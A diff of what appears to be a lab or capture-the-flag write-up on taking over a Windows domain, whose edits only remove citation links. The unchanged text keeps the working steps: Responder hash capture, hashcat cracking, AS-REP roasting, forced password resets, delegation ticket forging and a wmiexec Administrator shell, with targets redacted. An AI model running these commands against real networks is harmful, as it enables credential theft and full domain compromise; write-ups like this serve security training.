@@ -299,7 +299,7 @@ Responder recorded repeated SMB NetNTLMv2 challenge-response exchanges from `<TA
 [SMB] NTLMv2-SSP Hash     : <REDACTED>
 ```
 
-Hashcat mode `5600` tested the captured responses against the local `rockyou.txt` wordlist. It recovered the account password, shown here as `<REDACTED>`. The session reported all 43 captured responses cracked. This was offline password recovery, not decoding of an encoded value (Hashcat, n.d., [https://hashcat.net/wiki/doku.php?id=example_hashes](https://hashcat.net/wiki/doku.php?id=example_hashes)).
+Hashcat mode `5600` tested the captured responses against the local `rockyou.txt` wordlist. It recovered the account password, shown here as `<REDACTED>`. The session reported all 43 captured responses cracked. This was offline password recovery, not decoding of an encoded value.
 
 ```bash
 hashcat -m 5600 -a 0 /usr/share/responder/logs/SMB-NTLMv2-SSP-<TARGET_IP>.txt /usr/share/wordlists/rockyou.txt
@@ -329,7 +329,7 @@ The first question was answered at this point. The remaining work began only aft
 
 ### AS-REP Roasting and a Second Account
 
-With the first account's credentials, Impacket listed three domain users configured without Kerberos pre-authentication. Their names are redacted. One was selected for a password-recovery attempt, and `GetNPUsers` saved its AS-REP response locally (Fortra, n.d., [https://github.com/fortra/impacket/blob/master/examples/GetNPUsers.py](https://github.com/fortra/impacket/blob/master/examples/GetNPUsers.py)).
+With the first account's credentials, Impacket listed three domain users configured without Kerberos pre-authentication. Their names are redacted. One was selected for a password-recovery attempt, and `GetNPUsers` saved its AS-REP response locally.
 
 ```bash
 impacket-GetNPUsers '<REDACTED>/<REDACTED>:<REDACTED>' -dc-ip <TARGET_IP>
@@ -340,7 +340,7 @@ impacket-GetNPUsers '<REDACTED>/<REDACTED>' -no-pass -dc-ip <TARGET_IP> -outputf
 $krb5asrep$23$<REDACTED>
 ```
 
-The `$krb5asrep$23$` prefix identified Kerberos AS-REP etype 23. Hashcat mode `18200` recovered that account's password from `rockyou.txt` (Hashcat, 2018, [https://hashcat.net/forum/thread-7983.html](https://hashcat.net/forum/thread-7983.html)).
+The `$krb5asrep$23$` prefix identified Kerberos AS-REP etype 23. Hashcat mode `18200` recovered that account's password from `rockyou.txt`.
 
 ```bash
 hashcat -m 18200 -a 0 /tmp/VK/<REDACTED>.asrep /usr/share/wordlists/rockyou.txt
@@ -370,7 +370,7 @@ The collection completed in about 16 seconds and found 42 users, 55 groups and o
 | First controlled account `<REDACTED>` | `ForceChangePassword` | Account `<REDACTED>` | Set the next account's password |
 | Second controlled account `<REDACTED>` | `ForceChangePassword` | Delegation account `<REDACTED>` | Set the next account's password |
 
-Samba's `net rpc password` was used once per confirmed edge. Each change returned without an error, and an SMB login check with NetExec confirmed the new password before moving to the next account. The same redacted example below represents that repeated operation, with the appropriate source and target account substituted each time (Samba Team, n.d., [https://www.samba.org/samba/docs/current/man-html/net.8.html](https://www.samba.org/samba/docs/current/man-html/net.8.html)).
+Samba's `net rpc password` was used once per confirmed edge. Each change returned without an error, and an SMB login check with NetExec confirmed the new password before moving to the next account. The same redacted example below represents that repeated operation, with the appropriate source and target account substituted each time.
 
 ```bash
 net rpc password '<REDACTED>' '<REDACTED>' -U '<REDACTED>%<REDACTED>' -I <TARGET_IP> -S '<REDACTED>'
@@ -383,7 +383,7 @@ nxc smb <TARGET_IP> -u '<REDACTED>' -p '<REDACTED>' -d '<REDACTED>'
 
 ### Delegation and Administrator Shell
 
-The final controlled account could delegate to the target's CIFS service. Impacket `getST` used its confirmed password to request a service ticket while impersonating `Administrator`. It saved the ticket as a `.ccache` file (Fortra, n.d., [https://github.com/fortra/impacket/blob/master/examples/getST.py](https://github.com/fortra/impacket/blob/master/examples/getST.py)).
+The final controlled account could delegate to the target's CIFS service. Impacket `getST` used its confirmed password to request a service ticket while impersonating `Administrator`. It saved the ticket as a `.ccache` file.
 
 ```bash
 impacket-getST -dc-ip <TARGET_IP> -spn 'cifs/<REDACTED>' -impersonate Administrator '<REDACTED>/<REDACTED>:<REDACTED>'
@@ -396,7 +396,7 @@ impacket-getST -dc-ip <TARGET_IP> -spn 'cifs/<REDACTED>' -impersonate Administra
 [*] Saving ticket in <REDACTED>.ccache
 ```
 
-The first `wmiexec` attempt failed because `KRB5CCNAME` pointed to a shorter filename that did not exist. Using the saved ticket's exact filename fixed the issue. `wmiexec` opened a shell and `whoami` returned the domain Administrator identity (Fortra, n.d., [https://github.com/fortra/impacket/blob/master/examples/wmiexec.py](https://github.com/fortra/impacket/blob/master/examples/wmiexec.py)).
+The first `wmiexec` attempt failed because `KRB5CCNAME` pointed to a shorter filename that did not exist. Using the saved ticket's exact filename fixed the issue. `wmiexec` opened a shell and `whoami` returned the domain Administrator identity.
 
 ```bash
 KRB5CCNAME='/tmp/VK/<REDACTED>.ccache' impacket-wmiexec -k -no-pass -dc-ip <TARGET_IP> -target-ip <TARGET_IP> '<REDACTED>/Administrator@<REDACTED>'
